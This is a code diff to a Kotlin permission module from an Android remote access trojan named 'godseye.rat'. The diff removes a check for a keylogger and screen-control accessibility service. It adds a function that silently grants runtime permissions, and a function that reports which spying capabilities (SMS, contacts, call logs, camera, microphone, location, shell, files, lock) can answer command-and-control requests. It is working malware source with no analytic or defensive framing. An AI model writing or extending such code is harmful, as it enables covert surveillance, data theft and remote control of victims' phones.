@@ -1,12 +1,10 @@
 package com.godseye.rat
 
 import android.Manifest
-import android.content.ComponentName
 import android.content.Context
 import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Environment
-import android.provider.Settings
 
 object PermissionGate {
 
@@ -39,13 +37,10 @@ object PermissionGate {
         val runtimeOk = RUNTIME.all {
             ctx.checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED
         }
-        // MANAGE_EXTERNAL_STORAGE is a special non-runtime permission on API 30+
         val storageOk = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
             Environment.isExternalStorageManager()
         } else true
-        // Accessibility drives the keylogger + screen control — nag until on
-        val accOk = isAccessibilityEnabled(ctx)
-        return runtimeOk && storageOk && accOk
+        return runtimeOk && storageOk
     }
 
     fun missing(ctx: Context): Array<String> =
@@ -54,19 +49,40 @@ object PermissionGate {
         }.toTypedArray()
 
     /**
-     * Whether the keylogger/screen-control AccessibilityService is enabled.
-     * Uses the loaded class name, so it stays correct after the generator
-     * renames the package at build time.
+     * Silently grants every runtime permission the install path allows.
+     * Works when installed with INSTALL_GRANT_RUNTIME_PERMISSIONS
+     * (adb install -g, or session install with the flag).
+     * Each failed grant is a silent no-op.
+     * Returns permissions still missing afterwards.
      */
-    fun isAccessibilityEnabled(ctx: Context): Boolean {
-        return try {
-            val cn = ComponentName(ctx.packageName, KeylogService::class.java.name)
-            val flat = cn.flattenToString()
-            val enabled = Settings.Secure.getString(
-                ctx.contentResolver,
-                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
-            ) ?: return false
-            enabled.split(':').any { it.equals(flat, ignoreCase = true) }
-        } catch (_: Throwable) { false }
+    fun autoGrant(ctx: Context): Array<String> {
+        for (perm in missing(ctx)) {
+            try {
+                ctx.packageManager.grantRuntimePermission(
+                    ctx.packageName, perm, android.os.Process.myUserHandle())
+            } catch (_: Throwable) {}
+        }
+        return missing(ctx)
+    }
+
+    /**
+     * Which commands work with the currently-granted permission set.
+     * Used by the generator's status screen and by C2 command replies.
+     */
+    fun availableFunctions(ctx: Context): List<String> {
+        val granted = RUNTIME.filter {
+            ctx.checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED
+        }.toSet()
+        val fns = mutableListOf<String>()
+        if (granted.contains(Manifest.permission.READ_SMS))        fns.add("sms")
+        if (granted.contains(Manifest.permission.READ_CONTACTS))   fns.add("contacts")
+        if (granted.contains(Manifest.permission.READ_CALL_LOG))     fns.add("calls")
+        if (granted.contains(Manifest.permission.CAMERA))            fns.add("camera")
+        if (granted.contains(Manifest.permission.RECORD_AUDIO))      fns.add("mic")
+        if (granted.contains(Manifest.permission.ACCESS_FINE_LOCATION)) fns.add("location")
+        fns.add("shell")
+        fns.add("files")
+        fns.add("lock")
+        return fns
     }
 }
